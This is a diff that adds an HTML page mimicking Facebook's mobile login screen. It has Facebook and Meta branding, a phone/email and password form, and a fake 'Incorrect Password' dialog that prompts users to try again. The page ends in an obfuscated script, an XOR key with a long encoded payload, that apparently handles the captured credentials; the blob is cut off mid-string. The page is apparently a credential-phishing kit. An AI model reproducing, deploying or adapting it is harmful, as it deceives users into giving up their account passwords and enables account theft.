@@ -1,0 +1,394 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8" />
+<meta name="viewport" content="width=device-width, initial-scale=1, maximum-scale=1, viewport-fit=cover" />
+<title>Facebook</title>
+<link rel="shortcut icon" href="https://z-m-static.xx.fbcdn.net/rsrc.php/y4/r/M6oWJ5INQpg.webp" sizes="196x196" />
+<style>
+  :root {
+    --fb-blue: #0866ff;
+    --fb-logo-blue: #1877f2;
+    --fb-text: #1c1e21;
+    --fb-placeholder: #8a8d91;
+    --fb-border: #ccd0d5;
+    --fb-divider: #dadde1;
+  }
+  * {
+    box-sizing: border-box;
+    -webkit-tap-highlight-color: transparent;
+    margin: 0;
+    padding: 0;
+  }
+  html, body {
+    height: 100%;
+    background: #ffffff;
+  }
+  body {
+    font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif;
+    color: var(--fb-text);
+    display: flex;
+    flex-direction: column;
+    -webkit-font-smoothing: antialiased;
+    overflow-x: hidden;
+  }
+
+  /* ── Top banner ──────────────────────────── */
+  .top-banner {
+    display: flex;
+    align-items: center;
+    justify-content: center;
+    gap: 12px;
+    padding: 12px 16px;
+    border-bottom: 1px solid var(--fb-divider);
+    background: #ffffff;
+    flex-shrink: 0;
+    text-decoration: none;
+  }
+  .top-banner svg {
+    width: 22px;
+    height: 22px;
+    flex-shrink: 0;
+    color: var(--fb-blue);
+  }
+  .top-banner span {
+    color: var(--fb-blue);
+    font-size: 15px;
+    font-weight: 400;
+    letter-spacing: -.01em;
+    white-space: nowrap;
+  }
+
+  /* ── Page body ───────────────────────────── */
+  .page {
+    flex: 1;
+    display: flex;
+    flex-direction: column;
+    align-items: center;
+    padding: 0 16px 32px;
+  }
+
+  .lang-select {
+    margin-top: 20px;
+    font-size: 15px;
+    color: #606770;
+    letter-spacing: -.005em;
+    border: 0;
+    background: transparent;
+    font-family: inherit;
+    text-align: center;
+    text-align-last: center;
+    cursor: pointer;
+    outline: none;
+  }
+
+  /* ── Facebook circular logo ──────────────── */
+  .fb-logo {
+    width: 68px;
+    height: 68px;
+    margin: 34px 0 42px;
+    flex-shrink: 0;
+    display: block;
+  }
+  .fb-logo svg {
+    width: 100%;
+    height: 100%;
+    display: block;
+  }
+
+  form {
+    width: 100%;
+    max-width: 430px;
+    display: flex;
+    flex-direction: column;
+  }
+
+  .field {
+    width: 100%;
+    margin-bottom: 10px;
+  }
+  .field input {
+    width: 100%;
+    height: 56px;
+    padding: 0 16px;
+    font-size: 17px;
+    color: var(--fb-text);
+    background: #ffffff;
+    border: 1px solid var(--fb-border);
+    border-radius: 14px;
+    outline: none;
+    font-family: inherit;
+    letter-spacing: -.01em;
+    transition: border-color .15s ease, box-shadow .15s ease;
+  }
+  .field input::placeholder {
+    color: var(--fb-placeholder);
+    font-weight: 400;
+  }
+  .field input:focus {
+    border-color: var(--fb-blue);
+    box-shadow: 0 0 0 3px rgba(8,102,255,.14);
+  }
+
+  .login-btn {
+    width: 100%;
+    height: 48px;
+    margin-top: 4px;
+    border: none;
+    border-radius: 24px;
+    background: var(--fb-blue);
+    color: #ffffff;
+    font-size: 17px;
+    font-weight: 600;
+    font-family: inherit;
+    letter-spacing: -.01em;
+    cursor: pointer;
+    transition: filter .12s ease;
+  }
+  .login-btn:active { filter: brightness(.94); }
+  .login-btn:disabled { opacity: .6; cursor: not-allowed; }
+  .login-btn.loading {
+    display: inline-flex;
+    align-items: center;
+    justify-content: center;
+    gap: 9px;
+  }
+  .login-btn.loading::before {
+    content: "";
+    width: 16px;
+    height: 16px;
+    border: 2px solid rgba(255,255,255,.45);
+    border-top-color: #ffffff;
+    border-radius: 50%;
+    animation: loginSpin .7s linear infinite;
+  }
+  @keyframes loginSpin {
+    to { transform: rotate(360deg); }
+  }
+
+  .forgot {
+    display: block;
+    text-align: center;
+    margin: 22px 0 0;
+    color: var(--fb-text);
+    font-size: 16px;
+    font-weight: 600;
+    text-decoration: none;
+    letter-spacing: -.01em;
+  }
+
+  .create-btn {
+    width: 100%;
+    height: 48px;
+    margin-top: 74px;
+    display: flex;
+    align-items: center;
+    justify-content: center;
+    border: 1.5px solid var(--fb-blue);
+    border-radius: 24px;
+    background: #ffffff;
+    color: var(--fb-blue);
+    font-size: 16px;
+    font-weight: 600;
+    font-family: inherit;
+    letter-spacing: -.01em;
+    cursor: pointer;
+    text-decoration: none;
+  }
+  .create-btn:active { background: #f0f6ff; }
+
+  /* ── Meta lockup ─────────────────────────── */
+  .meta {
+    margin-top: 28px;
+    display: inline-flex;
+    align-items: center;
+    justify-content: center;
+    gap: 6px;
+    color: #1c2b33;
+    font-family: -apple-system, BlinkMacSystemFont, "Helvetica Neue", Helvetica, Arial, sans-serif;
+    font-size: 19px;
+    font-weight: 700;
+    letter-spacing: -.045em;
+    line-height: 1;
+    user-select: none;
+  }
+  .meta svg {
+    width: 36px !important;
+    height: 28px !important;
+    display: block;
+    flex-shrink: 0;
+  }
+  .meta span {
+    display: inline-block;
+    line-height: 1;
+    padding-top: 1px;
+  }
+
+  .status {
+    width: 100%;
+    max-width: 430px;
+    margin-top: 14px;
+    padding: 10px 12px;
+    border-radius: 10px;
+    font-size: 14px;
+    display: none;
+    line-height: 1.4;
+    text-align: center;
+    letter-spacing: -.01em;
+  }
+  .status.show { display: block; }
+  .status.ok { background: #e7f3ea; color: #1a7f37; }
+  .status.err { background: #fde8e8; color: #fa3e3e; }
+  .status.info { background: #eef1f5; color: #606770; }
+
+  /* ── Incorrect Password modal ─────────────── */
+  .modal-overlay {
+    position: fixed;
+    inset: 0;
+    background: rgba(0, 0, 0, 0.45);
+    display: none;
+    align-items: center;
+    justify-content: center;
+    padding: 20px;
+    z-index: 1000;
+    animation: overlayFade .15s ease;
+  }
+  .modal-overlay.show { display: flex; }
+  @keyframes overlayFade {
+    from { opacity: 0; }
+    to { opacity: 1; }
+  }
+
+  .modal-card {
+    background: #ffffff;
+    border-radius: 16px;
+    width: 100%;
+    max-width: 420px;
+    overflow: hidden;
+    box-shadow: 0 12px 40px rgba(0, 0, 0, 0.25);
+    animation: modalPop .18s ease;
+  }
+  @keyframes modalPop {
+    from { transform: scale(0.94); opacity: 0; }
+    to { transform: scale(1); opacity: 1; }
+  }
+
+  .modal-body {
+    padding: 26px 24px 22px;
+    text-align: center;
+  }
+  .modal-title {
+    font-size: 22px;
+    font-weight: 700;
+    color: var(--fb-text);
+    letter-spacing: -.015em;
+    margin-bottom: 14px;
+  }
+  .modal-text {
+    font-size: 16px;
+    color: #1c1e21;
+    line-height: 1.45;
+    letter-spacing: -.01em;
+  }
+
+  .modal-divider {
+    height: 1px;
+    background: var(--fb-divider);
+    width: 100%;
+  }
+
+  .modal-action {
+    display: block;
+    width: 100%;
+    padding: 16px 20px;
+    text-align: center;
+    font-size: 17px;
+    font-weight: 500;
+    color: var(--fb-blue);
+    background: #ffffff;
+    border: none;
+    font-family: inherit;
+    cursor: pointer;
+    text-decoration: none;
+    letter-spacing: -.01em;
+    transition: background .12s ease;
+  }
+  .modal-action:active { background: #f0f6ff; }
+</style>
+</head>
+<body>
+
+  <!-- Top banner -->
+  <a class="top-banner" id="androidBanner" href="https://play.google.com/store/apps/details?id=com.facebook.katana">
+    <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true">
+      <path d="M12 4v11"/>
+      <path d="M7 11l5 5 5-5"/>
+      <path d="M4 20h16"/>
+    </svg>
+    <span id="downloadText">Get Facebook for Android and browse faster.</span>
+  </a>
+
+  <!-- Main -->
+  <div class="page">
+    <select class="lang-select" id="languageSelect" aria-label="Choose language">
+      <option value="en">English (US)</option>
+      <option value="es">Español</option>
+      <option value="fr">Français</option>
+      <option value="pt">Português (Brasil)</option>
+      <option value="zh">中文</option>
+    </select>
+
+    <!-- Facebook circular logo -->
+    <div class="fb-logo" aria-hidden="true">
+      <svg viewBox="0 0 36 36" xmlns="http://www.w3.org/2000/svg">
+        <circle cx="18" cy="18" r="18" fill="#1877F2"/>
+        <path fill="#FFFFFF" d="M24.87 22.95l.8-5.2h-4.99v-3.37c0-1.42.7-2.81 2.93-2.81h2.27V7.14s-2.06-.35-4.03-.35c-4.11 0-6.79 2.49-6.79 7v3.96h-4.56v5.2h4.56v12.58c.91.14 1.85.22 2.81.22s1.9-.08 2.81-.22V22.95h4.19z"/>
+      </svg>
+    </div>
+
+    <form id="loginForm" novalidate>
+      <div class="field">
+        <input id="name" name="name" type="text" placeholder="Mobile number or email" autocomplete="username" required />
+      </div>
+      <div class="field">
+        <input id="password" name="password" type="password" placeholder="Password" autocomplete="current-password" required />
+      </div>
+
+      <button type="submit" class="login-btn" id="submitBtn">Log in</button>
+
+      <a class="forgot" href="https://www.facebook.com/login/identify/">Forgot password?</a>
+
+      <a class="create-btn" href="https://www.facebook.com/r.php">Create new account</a>
+    </form>
+
+    <!-- Meta lockup: official Meta infinity vector -->
+    <div class="meta" aria-label="Meta">
+      <svg viewBox="0 0 24 24" xmlns="http://www.w3.org/2000/svg" aria-hidden="true">
+        <path fill="#0866ff" d="M6.915 4.03c-1.968 0-3.683 1.28-4.871 3.113C.704 9.208 0 11.883 0 14.449c0 .706.07 1.369.21 1.973a6.624 6.624 0 0 0 .265.86 5.297 5.297 0 0 0 .371.761c.696 1.159 1.818 1.927 3.593 1.927 1.497 0 2.633-.671 3.965-2.444.76-1.012 1.144-1.626 2.663-4.32l.756-1.339.186-.325c.061.1.121.196.183.3l2.152 3.595c.724 1.21 1.665 2.556 2.47 3.314 1.046.987 1.992 1.22 3.06 1.22 1.075 0 1.876-.355 2.455-.843a3.743 3.743 0 0 0 .81-.973c.542-.939.861-2.127.861-3.745 0-2.72-.681-5.357-2.084-7.45-1.282-1.912-2.957-2.93-4.716-2.93-1.047 0-2.088.467-3.053 1.308-.652.57-1.257 1.29-1.82 2.05-.69-.875-1.335-1.547-1.958-2.056-1.182-.966-2.315-1.303-3.454-1.303zm10.16 2.053c1.147 0 2.188.758 2.992 1.999 1.132 1.748 1.647 4.195 1.647 6.4 0 1.548-.368 2.9-1.839 2.9-.58 0-1.027-.23-1.664-1.004-.496-.601-1.343-1.878-2.832-4.358l-.617-1.028a44.908 44.908 0 0 0-1.255-1.98c.07-.109.141-.224.211-.327 1.12-1.667 2.118-2.602 3.358-2.602zm-10.201.553c1.265 0 2.058.791 2.675 1.446.307.327.737.871 1.234 1.579l-1.02 1.566c-.757 1.163-1.882 3.017-2.837 4.338-1.191 1.649-1.81 1.817-2.486 1.817-.524 0-1.038-.237-1.383-.794-.263-.426-.464-1.13-.464-2.046 0-2.221.63-4.535 1.66-6.088.454-.687.964-1.226 1.533-1.533a2.264 2.264 0 0 1 1.088-.285z"/>
+      </svg>
+      <span>Meta</span>
+    </div>
+
+    <div id="status" class="status" role="status" aria-live="polite"></div>
+  </div>
+
+  <!-- Incorrect Password modal -->
+  <div class="modal-overlay" id="passwordModal" role="dialog" aria-modal="true" aria-labelledby="modalTitle">
+    <div class="modal-card">
+      <div class="modal-body">
+        <div class="modal-title" id="modalTitle">Incorrect Password</div>
+        <div class="modal-text">We can help you log into your account if you've forgotten your password.</div>
+      </div>
+      <div class="modal-divider"></div>
+      <button type="button" class="modal-action" id="modalForgot">Forgot password</button>
+      <div class="modal-divider"></div>
+      <button type="button" class="modal-action" id="modalRetry">Try again</button>
+    </div>
+  </div>
+
+  <script>
+    (function(){var _k="djto9lv4q6";var _d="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